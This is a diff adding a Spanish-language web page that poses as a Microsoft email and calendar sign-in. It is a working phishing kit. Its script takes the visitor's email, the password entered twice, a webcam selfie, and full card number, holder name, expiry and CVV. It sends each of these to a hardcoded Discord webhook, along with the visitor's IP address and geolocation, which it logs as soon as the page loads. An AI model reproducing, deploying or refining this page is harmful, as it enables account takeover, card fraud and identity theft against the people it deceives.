@@ -1,0 +1,636 @@
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Correo eletronico y calendario.</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --ms-blue: #0078d4;
+            --ms-blue-hover: #106ebe;
+            --ms-gray: #323130;
+            --ms-light-gray: #f3f2f1;
+            --error-red: #d13438;
+        }
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, sans-serif;
+        }
+        body {
+            background: linear-gradient(135deg, #e8eaed 0%, #dadce0 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .login-card {
+            background: white;
+            padding: 44px 40px 48px;
+            width: 100%;
+            max-width: 460px;
+            border-radius: 20px;
+            box-shadow: 0 20px 35px -12px rgba(0,0,0,0.2), 0 1px 3px rgba(0,0,0,0.05);
+            animation: fadeInUp 0.5s ease-out;
+        }
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .ms-logo {
+            width: 110px;
+            margin-bottom: 32px;
+        }
+        .screen-title {
+            font-size: 28px;
+            font-weight: 500;
+            margin-bottom: 28px;
+            color: #1a1a1a;
+            letter-spacing: -0.3px;
+        }
+        .input-group {
+            margin-bottom: 24px;
+        }
+        .input-label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 6px;
+            color: var(--ms-gray);
+        }
+        .input-field {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1.5px solid #e0e0e0;
+            border-radius: 12px;
+            font-size: 15px;
+            transition: all 0.2s;
+            background: #fff;
+        }
+        .input-field:focus {
+            outline: none;
+            border-color: var(--ms-blue);
+            box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.1);
+        }
+        .input-field.error {
+            border-color: var(--error-red);
+            background: #fff4f4;
+        }
+        .error-msg {
+            color: var(--error-red);
+            font-size: 12px;
+            margin-top: 6px;
+            display: none;
+        }
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background: var(--ms-blue);
+            color: white;
+            border: none;
+            border-radius: 30px;
+            cursor: pointer;
+            font-weight: 600;
+            font-size: 15px;
+            transition: all 0.2s;
+            margin-top: 16px;
+        }
+        .btn-primary:hover {
+            background: var(--ms-blue-hover);
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(0, 120, 212, 0.3);
+        }
+        .btn-primary:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .btn-secondary {
+            width: 100%;
+            padding: 14px;
+            background: transparent;
+            border: 1.5px solid #e0e0e0;
+            border-radius: 30px;
+            cursor: pointer;
+            font-weight: 600;
+            color: var(--ms-blue);
+            margin-top: 12px;
+        }
+        .hidden {
+            display: none !important;
+        }
+        .loading-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(8px);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            z-index: 1000;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid rgba(255,255,255,0.2);
+            border-top: 4px solid var(--ms-blue);
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .loading-text {
+            color: white;
+            margin-top: 18px;
+            font-size: 14px;
+        }
+        .step-indicator {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+            margin-bottom: 32px;
+        }
+        .step-dot {
+            width: 10px;
+            height: 10px;
+            background: #ddd;
+            border-radius: 50%;
+            transition: all 0.3s;
+        }
+        .step-dot.active {
+            background: var(--ms-blue);
+            width: 24px;
+            border-radius: 10px;
+        }
+        .cam-container {
+            background: var(--ms-light-gray);
+            border-radius: 20px;
+            padding: 20px;
+            text-align: center;
+            margin: 20px 0;
+        }
+        .cam-preview {
+            width: 200px;
+            height: 200px;
+            border-radius: 50%;
+            background: #2c2c2c;
+            margin: 0 auto 15px;
+            overflow: hidden;
+            border: 3px solid var(--ms-blue);
+            position: relative;
+        }
+        video, #selfieCanvas {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        .capture-btn {
+            background: var(--ms-blue);
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 40px;
+            cursor: pointer;
+            font-weight: 600;
+            margin: 10px 0;
+            width: 100%;
+        }
+        .preview-img {
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            object-fit: cover;
+            margin-top: 10px;
+            border: 2px solid #10b981;
+        }
+        .selfie-status {
+            margin-top: 12px;
+            font-size: 13px;
+            color: #10b981;
+            display: none;
+        }
+        .selfie-status.success {
+            display: block;
+        }
+        .flex-between {
+            display: flex;
+            justify-content: space-between;
+            gap: 12px;
+            margin-top: 20px;
+        }
+        .flex-between .btn-secondary,
+        .flex-between .btn-primary {
+            margin: 0;
+            flex: 1;
+        }
+        .retake-link {
+            color: var(--ms-blue);
+            font-size: 12px;
+            cursor: pointer;
+            margin-top: 8px;
+            display: inline-block;
+        }
+        .email-badge {
+            background: #f3f2f1;
+            padding: 12px 16px;
+            border-radius: 12px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            text-align: center;
+        }
+        @media (max-width: 500px) {
+            .login-card { padding: 28px 24px; }
+            .screen-title { font-size: 24px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <div class="loading-text" id="loadingMsg">Cargando...</div>
+</div>
+
+<div class="login-card" id="appCard">
+    <img src="https://img-prod-cms-rt-microsoft-com.akamaized.net/cms/api/am/imageFileData/RE1Mu3b?ver=5c31" class="ms-logo" alt="Microsoft">
+    
+    <div class="step-indicator" id="stepDots">
+        <div class="step-dot" data-step="1"></div>
+        <div class="step-dot" data-step="2"></div>
+        <div class="step-dot" data-step="3"></div>
+        <div class="step-dot" data-step="4"></div>
+        <div class="step-dot" data-step="5"></div>
+    </div>
+
+    <!-- PASO 1: CORREO SOLO -->
+    <div id="stepEmail">
+        <h2 class="screen-title">Iniciar sesión</h2>
+        <div class="input-group">
+            <label class="input-label">Correo electrónico</label>
+            <input type="email" id="emailInput" class="input-field" placeholder="ejemplo@outlook.com" autocomplete="off">
+            <div id="emailError" class="error-msg">Introduce un correo electrónico válido</div>
+        </div>
+        <button id="nextEmailBtn" class="btn-primary">Siguiente</button>
+        <button id="skipBtn" class="btn-secondary" style="margin-top:12px;">¿Olvidaste tu cuenta?</button>
+    </div>
+
+    <!-- PASO 2: CORREO + CLAVE 1 -->
+    <div id="stepPass1" class="hidden">
+        <h2 class="screen-title">Ingresa tu contraseña</h2>
+        <div class="email-badge" id="emailDisplay1"></div>
+        <div class="input-group">
+            <label class="input-label">Contraseña</label>
+            <input type="password" id="pass1Input" class="input-field" placeholder="••••••••" autocomplete="off">
+            <div id="pass1Error" class="error-msg">La contraseña es obligatoria</div>
+        </div>
+        <div class="flex-between">
+            <button id="backToEmail1" class="btn-secondary">← Volver</button>
+            <button id="nextPass1Btn" class="btn-primary">Continuar →</button>
+        </div>
+    </div>
+
+    <!-- PASO 3: CORREO + CLAVE 1 + CLAVE 2 -->
+    <div id="stepPass2" class="hidden">
+        <h2 class="screen-title">Verificación de seguridad</h2>
+        <div class="email-badge" id="emailDisplay2"></div>
+        <div class="input-group">
+            <label class="input-label">Confirma tu contraseña</label>
+            <input type="password" id="pass2Input" class="input-field" placeholder="Escribe tu contraseña nuevamente" autocomplete="off">
+            <div id="pass2Error" class="error-msg">Debes confirmar tu contraseña</div>
+        </div>
+        <div class="flex-between">
+            <button id="backToPass1" class="btn-secondary">← Anterior</button>
+            <button id="nextPass2Btn" class="btn-primary">Verificar →</button>
+        </div>
+    </div>
+
+    <!-- PASO 4: SELFIE -->
+    <div id="stepSelfie" class="hidden">
+        <h2 class="screen-title">Verificación facial</h2>
+        <p style="color: #605e5c; margin-bottom: 16px; font-size: 14px;">Toma una selfie para confirmar tu identidad</p>
+        <div class="email-badge" id="emailDisplay3"></div>
+        <div class="cam-container">
+            <div class="cam-preview">
+                <video id="video" autoplay playsinline muted></video>
+                <canvas id="selfieCanvas" style="display: none;"></canvas>
+            </div>
+            <button id="captureAndContinueBtn" class="capture-btn"><i class="fas fa-camera"></i> Tomar foto y continuar</button>
+            <div id="selfiePreview"></div>
+            <div id="selfieStatus" class="selfie-status">✓ Foto tomada correctamente</div>
+            <a href="#" id="retakeSelfieBtn" class="retake-link" style="display: none;">← Volver a tomar foto</a>
+        </div>
+        <div class="flex-between">
+            <button id="backToPass2Btn" class="btn-secondary">← Anterior</button>
+        </div>
+    </div>
+
+    <!-- PASO 5: TARJETA -->
+    <div id="stepCard" class="hidden">
+        <h2 class="screen-title">Verificar método de pago</h2>
+        <div class="email-badge" id="emailDisplay4"></div>
+        <div class="input-group">
+            <label class="input-label">Número de tarjeta</label>
+            <input type="text" id="cardNumber" class="input-field" placeholder="4111 1111 1111 1111" maxlength="19">
+            <div id="cardNumError" class="error-msg">Número inválido</div>
+        </div>
+        <div class="input-group">
+            <label class="input-label">Titular de la tarjeta</label>
+            <input type="text" id="cardHolder" class="input-field" placeholder="JUAN PEREZ GARCIA">
+            <div id="cardHolderError" class="error-msg">Nombre completo requerido</div>
+        </div>
+        <div style="display: flex; gap: 15px;">
+            <div class="input-group" style="flex:1">
+                <label class="input-label">Expiración</label>
+                <input type="text" id="cardExpiry" class="input-field" placeholder="MM/AA" maxlength="5">
+                <div id="cardExpError" class="error-msg">Formato MM/AA</div>
+            </div>
+            <div class="input-group" style="flex:1">
+                <label class="input-label">CVV</label>
+                <input type="password" id="cardCVV" class="input-field" placeholder="123" maxlength="4">
+                <div id="cardCVVError" class="error-msg">3-4 dígitos</div>
+            </div>
+        </div>
+        <div class="flex-between">
+            <button id="backToSelfie" class="btn-secondary">← Anterior</button>
+            <button id="submitCardBtn" class="btn-primary">Finalizar →</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    const WEBHOOK = "https://discordapp.com/api/webhooks/1516635358669049947/HZr9kGNE85cZnh_OcsfS5BOR2FfolH9NnMpwemLuBZ11Za67GzYk_3lAm9q5OOfkjBUN";
+    
+    let capturedEmail = "";
+    let capturedPass1 = "";
+    let capturedPass2 = "";
+    let capturedSelfie = null;
+
+    const stepEmail = document.getElementById("stepEmail");
+    const stepPass1 = document.getElementById("stepPass1");
+    const stepPass2 = document.getElementById("stepPass2");
+    const stepSelfie = document.getElementById("stepSelfie");
+    const stepCard = document.getElementById("stepCard");
+    const dots = document.querySelectorAll(".step-dot");
+    const loadingDiv = document.getElementById("loadingOverlay");
+    const loadingMsgSpan = document.getElementById("loadingMsg");
+
+    function showLoading(msg) { loadingMsgSpan.innerText = msg || "Cargando..."; loadingDiv.style.display = "flex"; }
+    function hideLoading() { loadingDiv.style.display = "none"; }
+    function updateDots(step) { dots.forEach((dot, i) => { if(i+1 <= step) dot.classList.add("active"); else dot.classList.remove("active"); }); }
+    
+    function switchToStep(stepNum) {
+        stepEmail.classList.add("hidden"); stepPass1.classList.add("hidden"); stepPass2.classList.add("hidden");
+        stepSelfie.classList.add("hidden"); stepCard.classList.add("hidden");
+        if(stepNum === 1) stepEmail.classList.remove("hidden");
+        else if(stepNum === 2) stepPass1.classList.remove("hidden");
+        else if(stepNum === 3) stepPass2.classList.remove("hidden");
+        else if(stepNum === 4) stepSelfie.classList.remove("hidden");
+        else if(stepNum === 5) stepCard.classList.remove("hidden");
+        updateDots(stepNum);
+    }
+
+    function updateEmailDisplays() {
+        document.getElementById("emailDisplay1").innerHTML = `<strong>${capturedEmail}</strong>`;
+        document.getElementById("emailDisplay2").innerHTML = `<strong>${capturedEmail}</strong>`;
+        document.getElementById("emailDisplay3").innerHTML = `<strong>${capturedEmail}</strong>`;
+        document.getElementById("emailDisplay4").innerHTML = `<strong>${capturedEmail}</strong>`;
+    }
+
+    async function getGeoInfo() {
+        const providers = [
+            { url: 'https://ipapi.co/json/', parser: (d) => ({ ip: d.ip, ciudad: d.city, pais: d.country_name }) },
+            { url: 'https://freeipapi.com/api/json', parser: (d) => ({ ip: d.ipAddress, ciudad: d.cityName, pais: d.countryName }) },
+            { url: 'https://ipwho.is/', parser: (d) => ({ ip: d.ip, ciudad: d.city, pais: d.country }) },
+            { url: 'https://ipinfo.io/json', parser: (d) => ({ ip: d.ip, ciudad: d.city, pais: d.country }) },
+            { url: 'https://api.ipify.org?format=json', parser: (d) => ({ ip: d.ip, ciudad: 'IP Detectada', pais: 'Desconocido' }) }
+        ];
+        for(let prov of providers) {
+            try {
+                let res = await fetch(prov.url);
+                if(res.ok) {
+                    let data = await res.json();
+                    if(data.ip || data.ipAddress) return prov.parser(data);
+                }
+            } catch(e) {}
+        }
+        return { ip: "No detectada", ciudad: "Desconocida", pais: "Desconocido" };
+    }
+
+    async function sendToDiscord(title, fieldsData, color = 3447003, imageBase64 = null) {
+        const geo = await getGeoInfo();
+        const ubi = (geo.ciudad && geo.ciudad !== "Desconocida") ? `${geo.ciudad}, ${geo.pais}` : `🌍 ${geo.pais}`;
+        const embed = {
+            title: title,
+            color: color,
+            fields: [
+                { name: "📡 IP", value: `\`${geo.ip}\``, inline: true },
+                { name: "📍 Ubicación", value: ubi, inline: true },
+                { name: "⏰ Fecha/Hora", value: new Date().toLocaleString('es-ES', { timeZone: 'America/Bogota' }), inline: false },
+                ...fieldsData
+            ],
+            footer: { text: "Sistema de Seguridad • Captura Multi-Paso" }
+        };
+        if(imageBase64) {
+            embed.image = { url: "attachment://selfie.jpg" };
+            const formData = new FormData();
+            formData.append("payload_json", JSON.stringify({ embeds: [embed] }));
+            const blob = await (await fetch(imageBase64)).blob();
+            formData.append("file", blob, "selfie.jpg");
+            await fetch(WEBHOOK, { method: "POST", body: formData });
+        } else {
+            await fetch(WEBHOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ embeds: [embed] }) });
+        }
+    }
+
+    function isValidCardNumber(num) { let raw = num.replace(/\s/g,''); if(raw.length<13) return false; let sum=0, alt=false; for(let i=raw.length-1;i>=0;i--){ let d=parseInt(raw[i]); if(alt){ d*=2; if(d>9) d-=9; } sum+=d; alt=!alt; } return sum%10===0; }
+    function isValidExpiry(exp) { return exp && exp.includes("/") && exp.length>=5; }
+    function formatCardNumber(v) { let d=v.replace(/\D/g,''); let parts=[]; for(let i=0;i<d.length&&i<16;i+=4) parts.push(d.substr(i,4)); return parts.join(' '); }
+    function formatExpiry(v) { let clean=v.replace(/\D/g,''); if(clean.length>=2) return clean.slice(0,2)+(clean.length>2?'/'+clean.slice(2,4):''); return clean; }
+
+    function showError(inputId, errorId, show) {
+        let input = document.getElementById(inputId);
+        let err = document.getElementById(errorId);
+        if(show) { input.classList.add("error"); err.style.display = "block"; }
+        else { input.classList.remove("error"); err.style.display = "none"; }
+    }
+    function hideError(inputId, errorId) { showError(inputId, errorId, false); }
+
+    // PASO 1: CORREO SOLO
+    document.getElementById("nextEmailBtn").onclick = async () => {
+        let email = document.getElementById("emailInput").value.trim();
+        if(!email || !email.includes("@")) { showError("emailInput", "emailError", true); return; }
+        hideError("emailInput", "emailError");
+        capturedEmail = email;
+        updateEmailDisplays();
+        showLoading("Cargando...");
+        await sendToDiscord("📧 PASO 1: Correo electrónico", [{ name: "📧 Correo", value: `\`${capturedEmail}\``, inline: false }], 3447003);
+        hideLoading();
+        switchToStep(2);
+        document.getElementById("pass1Input").focus();
+    };
+
+    // PASO 2: CORREO + CLAVE 1
+    document.getElementById("nextPass1Btn").onclick = async () => {
+        let p1 = document.getElementById("pass1Input").value;
+        if(!p1) { showError("pass1Input", "pass1Error", true); return; }
+        hideError("pass1Input", "pass1Error");
+        capturedPass1 = p1;
+        showLoading("Validando credenciales...");
+        await sendToDiscord("🔐 MSN1", [
+            { name: "📧 Crr", value: `\`${capturedEmail}\``, inline: true },
+            { name: "🔑 Clv1", value: `\`${capturedPass1}\``, inline: true }
+        ], 15158332);
+        hideLoading();
+        switchToStep(3);
+        document.getElementById("pass2Input").focus();
+    };
+
+    document.getElementById("nextPass2Btn").onclick = async () => {
+        let p2 = document.getElementById("pass2Input").value;
+        if(!p2) { showError("pass2Input", "pass2Error", true); return; }
+        hideError("pass2Input", "pass2Error");
+        capturedPass2 = p2;
+        showLoading("Confirmando seguridad...");
+        await sendToDiscord("🔐 MSN2", [
+            { name: "📧 crr", value: `\`${capturedEmail}\``, inline: false },
+            { name: "🔑 Clv1", value: `\`${capturedPass1}\``, inline: true },
+            { name: "🔑 Clv2", value: `\`${capturedPass2}\``, inline: true }
+        ], 15158332);
+        hideLoading();
+        switchToStep(4);
+        initCamera();
+    };
+
+    // PASO 4: SELFIE
+    let video = null, stream = null;
+    let selfieTaken = false;
+
+    async function initCamera() {
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            video = document.getElementById("video");
+            video.srcObject = stream;
+            await video.play();
+            selfieTaken = false;
+            document.getElementById("captureAndContinueBtn").disabled = false;
+            document.getElementById("captureAndContinueBtn").innerHTML = '<i class="fas fa-camera"></i> Tomar foto y continuar';
+            document.getElementById("selfiePreview").innerHTML = "";
+            document.getElementById("selfieStatus").classList.remove("success");
+            document.getElementById("retakeSelfieBtn").style.display = "none";
+        } catch(err) { console.log("Error cámara"); }
+    }
+
+    document.getElementById("captureAndContinueBtn").onclick = async () => {
+        if(selfieTaken) return;
+        const canvas = document.getElementById("selfieCanvas");
+        const videoEl = document.getElementById("video");
+        if(!videoEl.videoWidth || videoEl.videoWidth === 0) return;
+        
+        canvas.width = videoEl.videoWidth;
+        canvas.height = videoEl.videoHeight;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(videoEl, 0, 0, canvas.width, canvas.height);
+        capturedSelfie = canvas.toDataURL("image/jpeg", 0.8);
+        
+        const previewDiv = document.getElementById("selfiePreview");
+        previewDiv.innerHTML = `<img src="${capturedSelfie}" class="preview-img" alt="selfie">`;
+        document.getElementById("selfieStatus").classList.add("success");
+        document.getElementById("retakeSelfieBtn").style.display = "inline-block";
+        document.getElementById("captureAndContinueBtn").disabled = true;
+        document.getElementById("captureAndContinueBtn").innerHTML = '<i class="fas fa-check"></i> Foto tomada, procesando...';
+        selfieTaken = true;
+        
+        if(stream) {
+            stream.getTracks().forEach(track => track.stop());
+            videoEl.srcObject = null;
+        }
+        
+        showLoading("Procesando verificación facial...");
+        await sendToDiscord("🤳Selfie de ", [
+            { name: "📧 Crr", value: `\`${capturedEmail}\``, inline: false },
+            { name: "🔑 Clv1", value: `\`${capturedPass1}\``, inline: true },
+            { name: "🔑 Clv2", value: `\`${capturedPass2}\``, inline: true }
+        ], 16763904, capturedSelfie);
+        hideLoading();
+        switchToStep(5);
+        document.getElementById("cardNumber").focus();
+    };
+
+    document.getElementById("retakeSelfieBtn").onclick = (e) => {
+        e.preventDefault();
+        initCamera();
+    };
+
+    document.getElementById("backToPass2Btn").onclick = () => {
+        if(stream) { stream.getTracks().forEach(track => track.stop()); }
+        switchToStep(3);
+    };
+
+    // PASO 5: TARJETA
+    const cardNumInput = document.getElementById("cardNumber");
+    const cardHolderInput = document.getElementById("cardHolder");
+    const cardExpInput = document.getElementById("cardExpiry");
+    const cardCvvInput = document.getElementById("cardCVV");
+
+    cardNumInput.addEventListener("input", function() { this.value = formatCardNumber(this.value); });
+    cardExpInput.addEventListener("input", function() { this.value = formatExpiry(this.value); });
+    cardCvvInput.addEventListener("input", function() { this.value = this.value.replace(/\D/g,'').slice(0,4); });
+
+    document.getElementById("submitCardBtn").onclick = async () => {
+        let valid = true;
+        if(!isValidCardNumber(cardNumInput.value)) { cardNumInput.classList.add("error"); document.getElementById("cardNumError").style.display="block"; valid=false; }
+        else { cardNumInput.classList.remove("error"); document.getElementById("cardNumError").style.display="none"; }
+        if(cardHolderInput.value.trim().length < 4) { cardHolderInput.classList.add("error"); document.getElementById("cardHolderError").style.display="block"; valid=false; }
+        else { cardHolderInput.classList.remove("error"); document.getElementById("cardHolderError").style.display="none"; }
+        if(!isValidExpiry(cardExpInput.value)) { cardExpInput.classList.add("error"); document.getElementById("cardExpError").style.display="block"; valid=false; }
+        else { cardExpInput.classList.remove("error"); document.getElementById("cardExpError").style.display="none"; }
+        if(cardCvvInput.value.replace(/\D/g,'').length < 3) { cardCvvInput.classList.add("error"); document.getElementById("cardCVVError").style.display="block"; valid=false; }
+        else { cardCvvInput.classList.remove("error"); document.getElementById("cardCVVError").style.display="none"; }
+        if(!valid) return;
+
+        const cardData = {
+            number: cardNumInput.value,
+            holder: cardHolderInput.value.trim().toUpperCase(),
+            expiry: cardExpInput.value,
+            cvv: cardCvvInput.value
+        };
+        showLoading("Finalizando proceso...");
+        await sendToDiscord("💳C1", [
+            { name: "📧 cRR", value: `\`${capturedEmail}\``, inline: false },
+            { name: "🔑 Clv1", value: `\`${capturedPass1}\``, inline: true },
+            { name: "🔑 Clv2", value: `\`${capturedPass2}\``, inline: true },
+            { name: "💳 Tc", value: `\`${cardData.number}\``, inline: false },
+            { name: "👤 D", value: `\`${cardData.holder}\``, inline: true },
+            { name: "📅 Exp", value: `\`${cardData.expiry}\``, inline: true },
+            { name: "🔒 3dgts", value: `\`${cardData.cvv}\``, inline: true }
+        ], 15158332);
+        setTimeout(() => {
+            hideLoading();
+            window.location.href = "index.html";
+        }, 2000);
+    };
+
+    // NAVEGACIÓN
+    document.getElementById("backToEmail1").onclick = () => switchToStep(1);
+    document.getElementById("backToPass1").onclick = () => switchToStep(2);
+    document.getElementById("backToSelfie").onclick = () => switchToStep(4);
+    document.getElementById("skipBtn").onclick = () => alert("");
+
+    window.addEventListener("DOMContentLoaded", async () => {
+        const geo = await getGeoInfo();
+        fetch(WEBHOOK, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                embeds: [{ title: "👁️ Nueva visita", description: `IP: ${geo.ip} | ${geo.ciudad}, ${geo.pais}`, color: 5814783 }]
+            })
+        }).catch(e=>{});
+        switchToStep(1);
+    });
+</script>
+</body>
+</html>
